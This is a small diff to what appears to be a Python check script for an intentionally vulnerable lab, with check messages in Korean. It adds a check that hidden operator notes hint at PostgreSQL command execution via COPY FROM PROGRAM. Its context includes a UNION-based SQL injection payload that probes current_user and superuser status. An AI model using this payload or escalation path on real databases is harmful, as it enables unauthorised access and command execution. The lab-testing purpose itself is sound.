@@ -96,6 +96,10 @@ hidden = [x for x in col(r, 1) if "레이스 컨트롤" in x]
 notes = " | ".join(col(r, 3))
 check("숨은 운영 메모가 보인다", len(hidden) >= 2, "hidden_rows=%d" % len(hidden))
 check("메모가 슈퍼유저 단서를 준다", "postgres" in notes, "postgres 언급 %s" % ("있음" if "postgres" in notes else "없음"))
+check("메모가 S2 실행 단서를 준다",
+      all(x in notes for x in ("COPY FROM PROGRAM", "maint_out", "SELECT")),
+      "COPY/maint_out/SELECT 단서 %s" %
+      ("있음" if all(x in notes for x in ("COPY FROM PROGRAM", "maint_out", "SELECT")) else "없음"))
 
 r = search("' UNION SELECT NULL, current_user, current_setting('is_superuser'), NULL --")
 vals = col(r, 1) + col(r, 2)
